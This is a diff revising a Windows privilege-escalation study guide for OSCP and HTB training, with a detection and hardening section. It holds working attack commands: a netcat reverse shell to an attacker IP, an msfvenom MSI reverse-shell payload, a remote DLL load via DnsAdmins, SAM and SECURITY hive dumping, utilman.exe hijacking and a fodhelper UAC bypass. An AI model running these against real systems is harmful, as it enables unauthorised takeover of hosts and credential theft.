@@ -1,6 +1,6 @@
 ---
 title: "Windows Privilege Escalation"
-description: "Complete Windows local privilege escalation playbook: situational awareness, dangerous user privileges (SeImpersonate, SeDebug, SeBackup, SeTakeOwnership), built-in groups, vulnerable services, weak permissions, UAC bypass, DLL hijacking, and kernel exploits."
+description: "Complete Windows local privilege escalation playbook: situational awareness, token privileges (SeImpersonate, SeDebug, SeBackup, SeRestore, SeTakeOwnership, SeLoadDriver), privileged groups, service/ACL/unquoted-path/DLL hijacking, UAC bypass, detection, and exam checklist."
 chapter: 5
 phase: "Privilege Escalation"
 difficulty: "intermediate"
@@ -15,73 +15,78 @@ relatedLinks:
 
 ## Mental Model
 
-Windows privilege escalation is rarely about a flashy kernel zero-day. It is almost always about **abusing identity delegation, misconfigured permissions, or trusted execution contexts** to move from a low-privileged user token to `NT AUTHORITY\SYSTEM` (or a higher-privileged service/admin account).
+Windows local privilege escalation is rarely a kernel zero-day. It almost always exploits **how the Security Reference Monitor (SRM) evaluates tokens, privileges, and discretionary ACLs**—moving from a low-privilege user token (`Medium IL`) to `NT AUTHORITY\SYSTEM` or a higher-privileged service/domain account.
 
 ---
 
-## 1. Situational Awareness & Initial Enumeration
+## 1. Situational Awareness & Baseline Enumeration
 
-Run these checks before reaching for automated tools:
+Run fast native commands before dropping automated scanners:
 
 ```cmd
-whoami /all
-hostname && systeminfo
-net users && net localgroup administrators
-schtasks /query /fo LIST /v
+whoami /all                                    # User SID, groups, Integrity Level & token privileges
+hostname && systeminfo                         # OS build, hotfixes (KBs), domain, architecture
+net users && net localgroup administrators     # Local accounts & admin group members
+schtasks /query /fo LIST /v                    # Scheduled tasks & run-as accounts
 wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\\"
-netstat -ano
-cmdkey /list
+netstat -ano                                   # Listening localhost-only services (internal panels!)
+cmdkey /list                                   # Cached Windows Credential Manager entries
 ```
 
-### Automated Enumeration Tools
+### Automated Enumeration Suite
 
-- **WinPEAS (`winpeasx64.exe`)**: Comprehensive check of tokens, services, registry autoruns, creds, and unquoted paths.
-- **PowerUp.ps1**: Classic PowerShell service/DLL/registry abuse checker (`Invoke-AllChecks`).
-- **SharpUp.exe**: C# port of PowerUp suitable for in-memory execution.
-- **Seatbelt.exe**: Host survey focused on situational awareness and defensive controls.
-- **Watson / WES-NG**: Missing-patch kernel exploit correlation from `systeminfo` output.
+```cmd
+# WinPEAS: comprehensive host survey (tokens, services, registry, creds, unquoted paths)
+.\winPEASx64.exe
+
+# SharpUp (C# port of PowerUp — suitable for in-memory execute-assembly)
+.\SharpUp.exe audit
+
+# Seatbelt (OPSEC-oriented host & defensive posture survey)
+.\Seatbelt.exe -group=all
+
+# PowerUp (PowerShell)
+powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Invoke-AllChecks"
+
+# Missing-patch correlation (run offline on attacker Linux host against saved systeminfo.txt)
+python3 wes.py systeminfo.txt --impact "Elevation of Privilege"
+```
 
 ---
 
-## 2. Abusing Windows User Privileges (`whoami /priv`)
+## 2. Abusing Windows Token Privileges (`whoami /priv`)
 
-Check the **State** column—many tools automatically enable `Disabled` privileges assigned to your token via `AdjustTokenPrivileges`.
+Even when a privilege reads **`Disabled`**, if it is *assigned* to your token, any tool can enable it immediately via `AdjustTokenPrivileges` without elevation.
 
-| Privilege | Impact | Primary Abuse Technique |
-|---|---|---|
-| **`SeImpersonatePrivilege` / `SeAssignPrimaryTokenPrivilege`** | Direct `SYSTEM` | Potato family (`GodPotato`, `PrintSpoofer`, `SweetPotato`, `RoguePotato`) |
-| **`SeDebugPrivilege`** | Direct `SYSTEM` | Open `winlogon.exe` / `lsass.exe` to steal tokens or dump process memory |
-| **`SeBackupPrivilege`** | Domain/Local Admin | Read any file ignoring DACLs (`reg save hklm\sam`, `diskshadow` + `robocopy /b` for `NTDS.dit`) |
-| **`SeRestorePrivilege`** | Direct `SYSTEM` | Write/modify any file or registry key regardless of ACL |
-| **`SeTakeOwnershipPrivilege`** | Direct `SYSTEM` | `takeown /f <file>` + `icacls <file> /grant %USERNAME%:F` on system binaries/services |
-| **`SeLoadDriverPrivilege`** | Kernel / `SYSTEM` | Load vulnerable signed driver (e.g., `Capcom.sys`) and execute Ring 0 payload |
+| Privilege | Underlying Mechanism | Impact | Primary Tool / Abuse |
+|---|---|---|---|
+| **`SeImpersonatePrivilege` / `SeAssignPrimaryTokenPrivilege`** | Allows impersonating a client token connecting to a local RPC/named pipe (DCOM/Print Spooler/Named Pipe) | Direct `SYSTEM` | `GodPotato`, `PrintSpoofer`, `SweetPotato`, `RoguePotato` |
+| **`SeDebugPrivilege`** | Bypasses DACL checks when opening non-PPL processes (`OpenProcess`) | Direct `SYSTEM` | Steal `winlogon.exe` token or dump `lsass.exe` |
+| **`SeBackupPrivilege`** | Opens files with `FILE_FLAG_BACKUP_SEMANTICS`, bypassing read DACLs | Local/Domain Admin | `reg save hklm\sam`, `diskshadow` + `robocopy /b` for `NTDS.dit` |
+| **`SeRestorePrivilege`** | Bypasses write DACLs on any file/registry key | Direct `SYSTEM` | Overwrite service binary or `utilman.exe` |
+| **`SeTakeOwnershipPrivilege`** | Grants `WRITE_OWNER` on any object, allowing caller to assign themselves ownership & `FullControl` | Direct `SYSTEM` | `takeown /f` + `icacls /grant` |
+| **`SeLoadDriverPrivilege`** | Permits loading kernel-mode drivers (`NtLoadDriver`) | Ring 0 / `SYSTEM` | Load signed vulnerable driver (`Capcom.sys` / BYOVD) |
 
-### Example: `SeImpersonatePrivilege` via GodPotato / PrintSpoofer
+### Practical Privilege Abuse Commands
 
 ```cmd
-# Modern Windows 10/11 & Server 2016–2022
+# 1. SeImpersonatePrivilege — GodPotato (Windows 10/11 & Server 2016–2022)
 GodPotato-NET4.exe -cmd "cmd /c whoami"
 GodPotato-NET4.exe -cmd "C:\Temp\nc.exe <ATTACKER_IP> 4444 -e cmd.exe"
 
-# PrintSpoofer (Server 2016/2019, Windows 10)
+# PrintSpoofer (Server 2016/2019 & Windows 10)
 PrintSpoofer64.exe -i -c powershell.exe
-```
 
-### Example: `SeTakeOwnershipPrivilege`
-
-```cmd
+# 2. SeTakeOwnershipPrivilege -> hijack binary
 takeown /f "C:\Windows\System32\utilman.exe"
 icacls "C:\Windows\System32\utilman.exe" /grant "%USERNAME%":F
 copy C:\Windows\System32\cmd.exe C:\Windows\System32\utilman.exe
-```
 
-### Example: `SeBackupPrivilege` (Local SAM Extraction)
-
-```cmd
+# 3. SeBackupPrivilege -> dump offline SAM/SYSTEM/SECURITY hives
 reg save HKLM\SAM C:\Temp\sam.hive
 reg save HKLM\SYSTEM C:\Temp\system.hive
 reg save HKLM\SECURITY C:\Temp\security.hive
-# Offline extraction on Kali:
+# Offline parse on Linux:
 # impacket-secretsdump -sam sam.hive -system system.hive -security security.hive LOCAL
 ```
 
@@ -89,68 +94,71 @@ reg save HKLM\SECURITY C:\Temp\security.hive
 
 ## 3. Abusing Built-In Privileged Groups
 
-| Group | Escalation Mechanism |
+| Group | Escalation Path |
 |---|---|
-| **Backup Operators** | Carries `SeBackupPrivilege` & `SeRestorePrivilege` — dump `SAM`/`SYSTEM` or `NTDS.dit` via shadow copy |
-| **Server Operators** | Can start/stop/reconfigure services on Domain Controllers (`sc config <svc> binPath= "..."`) |
-| **Print Operators** | Has `SeLoadDriverPrivilege` — load vulnerable driver to elevate to Ring 0 |
-| **DnsAdmins** | Can specify arbitrary DLL loaded by `dns.exe` (runs as `SYSTEM` on DC) via `dnscmd /config /serverlevelplugindll \\ip\share\evil.dll` |
-| **Hyper-V Administrators** | Mount host drives or create VMs/hardlinks to overwrite protected OS files |
-| **Event Log Readers** | Read `Security` / `PowerShell` logs (`wevtutil qe Security`) for accidentally logged plaintext passwords |
+| **Backup Operators** | Holds `SeBackupPrivilege` & `SeRestorePrivilege` — read `NTDS.dit` via shadow copy or dump `SAM`/`SYSTEM` |
+| **Server Operators** | Can modify service `binPath` and start/stop services on Domain Controllers |
+| **Print Operators** | Holds `SeLoadDriverPrivilege` — load a vulnerable driver to reach Ring 0 |
+| **DnsAdmins** | Can register a custom DLL loaded by `dns.exe` (`SYSTEM` on DC) |
+| **Hyper-V Administrators** | Mount host drives or create VMs/hardlinks to overwrite protected files |
+| **Event Log Readers** | Query Security/PowerShell logs (`wevtutil qe Security`) for accidentally logged credentials |
 
 ```cmd
-# Server Operators: hijack existing service binary path
+# Server Operators: hijack existing service binary path (NOTE the space after binPath=)
 sc config VSS binPath= "cmd /c net localgroup administrators <USER> /add"
 sc stop VSS && sc start VSS
 
-# DnsAdmins: load plugin DLL as SYSTEM on Domain Controller
+# DnsAdmins: load arbitrary plugin DLL into dns.exe (SYSTEM on DC)
 dnscmd.exe /config /serverlevelplugindll \\<ATTACKER_IP>\share\payload.dll
 sc.exe stop dns && sc.exe start dns
 ```
 
 ---
 
-## 4. Vulnerable Services & Weak Permissions
+## 4. Vulnerable Services, Unquoted Paths & Registry Misconfigurations
 
 ### A. Weak Service Permissions (`SERVICE_CHANGE_CONFIG`)
 
-Check with `accesschk.exe` (Sysinternals) or PowerShell:
-
 ```cmd
+# Enumerate modifiable services with Sysinternals accesschk.exe
 accesschk.exe -uwcqv "Authenticated Users" * /accepteula
 accesschk.exe -uwcqv "%USERNAME%" * /accepteula
 
-# If modifiable:
+# Check a specific service's start/stop & modify rights
+sc qc <SERVICE>
 sc config <SERVICE> binPath= "C:\Temp\shell.exe"
 sc stop <SERVICE> && sc start <SERVICE>
 ```
 
 ### B. Unquoted Service Paths
 
-If a service path contains spaces **and is not wrapped in quotes** (e.g., `C:\Program Files\App Folder\Service.exe`), Windows searches:
+When `binPath` contains spaces **without surrounding double quotes** (e.g., `C:\Program Files\App Folder\Service.exe`), Windows `CreateProcess` tries each space boundary in order:
 1. `C:\Program.exe`
 2. `C:\Program Files\App.exe`
 3. `C:\Program Files\App Folder\Service.exe`
 
-If any intermediate directory is writable (`icacls "C:\Program Files\App Folder"`), drop your binary at the matching path and restart the service.
+Check intermediate directory ACLs with `icacls "C:\Program Files\App Folder"`. If writable, drop your binary at the matching path and restart the service (or wait for reboot).
 
-### C. Weak File / Folder Permissions on Service Binaries or `PATH`
+### C. Weak File / `PATH` Permissions & DLL Hijacking
 
-If a `SYSTEM` service loads a binary or DLL from a writable directory, replace the binary or perform **DLL search-order hijacking** (see the dedicated [DLL Hijacking deep dive](/blog/dll-hijacking/)).
+If a `SYSTEM` service executes a binary or loads a missing DLL from a user-writable directory, overwrite the binary or perform **DLL search-order hijacking** (see [DLL Hijacking deep dive](/blog/dll-hijacking/)).
 
-### D. Registry Autoruns & `AlwaysInstallElevated`
+### D. `AlwaysInstallElevated`
 
 ```cmd
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 ```
 
-If **both** return `0x1`, any user can install an arbitrary `.msi` package as `SYSTEM`:
+If **both** return `0x1`, any standard user can execute an arbitrary `.msi` package as `SYSTEM`:
 
 ```bash
-# Generate MSI payload on attacker machine
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f msi -o priv.msi
-# On target:
+# Attacker: build MSI reverse shell
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f msi -o priv.msi
+```
+
+```cmd
+# Target: silent install runs as SYSTEM
 msiexec /quiet /qn /i C:\Temp\priv.msi
 ```
 
@@ -158,40 +166,45 @@ msiexec /quiet /qn /i C:\Temp\priv.msi
 
 ## 5. User Account Control (UAC) Bypass
 
-When an account belongs to `Administrators` with a filtered medium-integrity token (`whoami /groups` shows `Medium Mandatory Level`), UAC protects the high-integrity token. Common auto-elevating bypasses (for lab/authorized assessments) target `fodhelper.exe`, `eventvwr.exe`, or `computerdefaults.exe` via `HKCU\Software\Classes\ms-settings\Shell\Open\command` hijacking.
+When a user is in `Administrators` with a **filtered token** (`whoami /groups` shows `Medium Mandatory Level`), UAC gates elevation to `High IL`. Auto-elevating binaries (`fodhelper.exe`, `eventvwr.exe`, `computerdefaults.exe`) trust `HKCU\Software\Classes\ms-settings\Shell\Open\command` before `HKLM`:
 
-> **OPSEC:** Registry-based `fodhelper` UAC bypasses are heavily signatured by Defender/EDR. Always test in an isolated VM and revert registry keys immediately.
+```powershell
+New-Item "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Force
+Set-ItemProperty "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "(Default)" -Value "C:\Temp\shell.exe"
+New-ItemProperty "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "DelegateExecute" -Value "" -Force
+Start-Process "C:\Windows\System32\fodhelper.exe"
+```
 
----
-
-## 6. Named Pipes, Processes & Kernel Exploits
-
-- **Inter-Process Communication (IPC) & Named Pipes**: Enumerate pipes (`[System.IO.Directory]::GetFiles("\\.\pipe\")`) for weak ACLs allowing command injection into privileged services.
-- **Credential Pillaging**: Check `Unattend.xml`, `sysprep.inf`, PowerShell `ConsoleHost_history.txt` (`(Get-PSReadlineOption).HistorySavePath`), IIS `web.config`, PuTTY/WinSCP sessions, and Sticky Notes SQLite DBs (full credential hunting covered in **Chapter 06**).
-- **Kernel Exploits**: Treat kernel exploits (e.g., PrintNightmare, EternalBlue, legacy Win7/Server 2008 R2 CVEs) as a **last resort**—failed exploitation causes BSODs and service outages.
-
----
-
-## 7. Defensive Detection & Hardening
-
-- Monitor **Event ID 7045** (New Service Installed) and **Event ID 4697** (Service Installed in System) for anomalous `binPath` values or `cmd.exe` launchers.
-- Alert on `SeLoadDriverPrivilege` / `SeDebugPrivilege` usage by non-administrative binaries.
-- Audit service ACLs, unquoted paths, and `DnsAdmins` / `Server Operators` / `Backup Operators` memberships regularly.
-- Keep `AlwaysInstallElevated` disabled (`0x0`) and set UAC to **Always Notify**.
+> **OPSEC:** `fodhelper` registry hijacking is heavily signatured by Defender/EDR. Use only inside authorized labs and clean up `HKCU:\Software\Classes\ms-settings` immediately afterward.
 
 ---
 
-## 8. HTB / THM / OSCP Windows PrivEsc Exam Checklist
+## 6. Credential Pillaging & Kernel Exploits
 
-1. Run `whoami /all` — check **every** privilege (`SeImpersonate`, `SeBackup`, `SeDebug`, `SeTakeOwnership`, `SeLoadDriver`) and group (`DnsAdmins`, `Server Operators`, `Backup Operators`, `Hyper-V Admins`).
-2. Check **PowerShell history** (`ConsoleHost_history.txt`), `cmdkey /list`, `Unattend.xml`, and `HKLM\...\Winlogon` AutoLogon creds (see [Sauna](/labs/sauna/)).
-3. Inspect non-Microsoft services (`wmic service get ...`), unquoted paths, and writable folders on `PATH`.
+- **History & configs:** `(Get-PSReadlineOption).HistorySavePath` (`ConsoleHost_history.txt`), `Unattend.xml`, `sysprep.inf`, IIS `web.config`, `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon` (`DefaultPassword`), PuTTY/WinSCP sessions.
+- **Named pipes:** `[System.IO.Directory]::GetFiles("\\.\pipe\")` for weak ACLs allowing privileged IPC injection.
+- **Kernel exploits:** Treat as a **last resort**—failed exploitation risks BSODs and service disruption.
+
+---
+
+## 7. Detection, Hardening & Exam Checklist
+
+**Detection & Hardening:**
+- Monitor **Event ID `7045` / `4697`** (new/modified services), **Event ID `4672`** (special privileges assigned), and `SeLoadDriverPrivilege` / `SeDebugPrivilege` anomalies.
+- Keep `AlwaysInstallElevated` disabled (`0x0`), audit service DACLs and unquoted paths, minimize `DnsAdmins`/`Server Operators`/`Backup Operators` memberships, and set UAC to **Always Notify**.
+
+**HTB / THM / OSCP Exam Checklist:**
+1. `whoami /all` — inspect every privilege and group membership.
+2. Check PowerShell history, `cmdkey /list`, `Unattend.xml`, and `Winlogon` AutoLogon creds.
+3. Audit non-Microsoft services, unquoted paths, and writable `PATH` folders.
 4. Check `AlwaysInstallElevated` in both `HKLM` and `HKCU`.
-5. Run `WinPEASx64.exe` and `SharpUp.exe`, then verify **listening localhost ports** (`netstat -ano`) for internal web/DB admin consoles you can forward via Chisel/Ligolo-ng.
-6. Check `systeminfo` patches against **WES-NG** only if permission/credential paths are exhausted.
+5. Run `WinPEASx64.exe` / `SharpUp.exe` and inspect `netstat -ano` for localhost-only admin panels.
+6. Correlate `systeminfo` patches against `wes.py` only after configuration/credential paths are exhausted.
 
 ---
 
-## Next Step
+## References
 
-For Unix/Linux hosts and containers, continue to **Chapter 06: Linux Privilege Escalation**.
+- Microsoft Learn — [Privilege Constants (`winnt.h`)](https://learn.microsoft.com/en-us/windows/win32/secauthz/privilege-constants)
+- Microsoft Learn — [Sysinternals `AccessChk`](https://learn.microsoft.com/en-us/sysinternals/downloads/accesschk)
+- MITRE ATT&CK — [T1548: Abuse Elevation Control Mechanism](https://attack.mitre.org/techniques/T1548/) & [T1574: Hijack Execution Flow](https://attack.mitre.org/techniques/T1574/)
